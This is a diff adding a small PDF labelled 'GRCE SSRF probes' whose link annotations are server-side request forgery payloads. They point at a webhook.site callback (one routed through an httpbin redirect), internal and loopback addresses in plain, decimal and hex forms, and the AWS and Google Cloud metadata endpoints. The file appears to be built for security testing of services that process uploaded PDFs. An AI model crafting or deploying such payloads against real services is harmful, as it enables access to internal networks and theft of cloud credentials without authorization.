@@ -1,0 +1,64 @@
+%PDF-1.4
+%‚„œ”
+1 0 obj
+<</Type/Catalog/Pages 2 0 R>>
+endobj
+2 0 obj
+<</Type/Pages/Count 1/Kids[3 0 R]>>
+endobj
+3 0 obj
+<</Type/Page/Parent 2 0 R/MediaBox[0 0 400 400]/Resources<<>>/Contents 4 0 R/Annots[5 0 R 6 0 R 7 0 R 8 0 R 9 0 R 10 0 R 11 0 R 12 0 R 13 0 R]>>
+endobj
+4 0 obj
+<</Length 46>>stream
+BT /F1 10 Tf 10 20 Td (GRCE SSRF probes) Tj ET
+endstream
+endobj
+5 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 50 300 70]/A<</Type/Action/S/URI/URI(https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/ctrl_normal_SSRF_1797960970)>>>>
+endobj
+6 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 80 300 100]/A<</Type/Action/S/URI/URI(https://httpbin.org/redirect-to?url=https://webhook.site/db27b173-81b2-464d-977b-fef30b175ad2/via_redirect_SSRF_1797960970)>>>>
+endobj
+7 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 110 300 130]/A<</Type/Action/S/URI/URI(http://10.0.0.1/test_SSRF_1797960970)>>>>
+endobj
+8 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 140 300 160]/A<</Type/Action/S/URI/URI(http://127.0.0.1/lo_SSRF_1797960970)>>>>
+endobj
+9 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 170 300 190]/A<</Type/Action/S/URI/URI(http://169.254.169.254/latest/meta-data/)>>>>
+endobj
+10 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 200 300 220]/A<</Type/Action/S/URI/URI(http://localhost/localhost_SSRF_1797960970)>>>>
+endobj
+11 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 230 300 250]/A<</Type/Action/S/URI/URI(http://metadata.google.internal/computeMetadata/v1/)>>>>
+endobj
+12 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 260 300 280]/A<</Type/Action/S/URI/URI(http://2130706433/decimal_SSRF_1797960970)>>>>
+endobj
+13 0 obj
+<</Type/Annot/Subtype/Link/Rect[0 290 300 310]/A<</Type/Action/S/URI/URI(http://0x7f000001/hex_SSRF_1797960970)>>>>
+endobj
+xref
+0 14
+0000000000 65535 f 
+0000000015 00000 n 
+0000000060 00000 n 
+0000000111 00000 n 
+0000000271 00000 n 
+0000000364 00000 n 
+0000000541 00000 n 
+0000000756 00000 n 
+0000000886 00000 n 
+0000001015 00000 n 
+0000001149 00000 n 
+0000001286 00000 n 
+0000001432 00000 n 
+0000001568 00000 n 
+trailer
+<</Size 14/Root 1 0 R>>
+startxref
+1700
+%%EOF
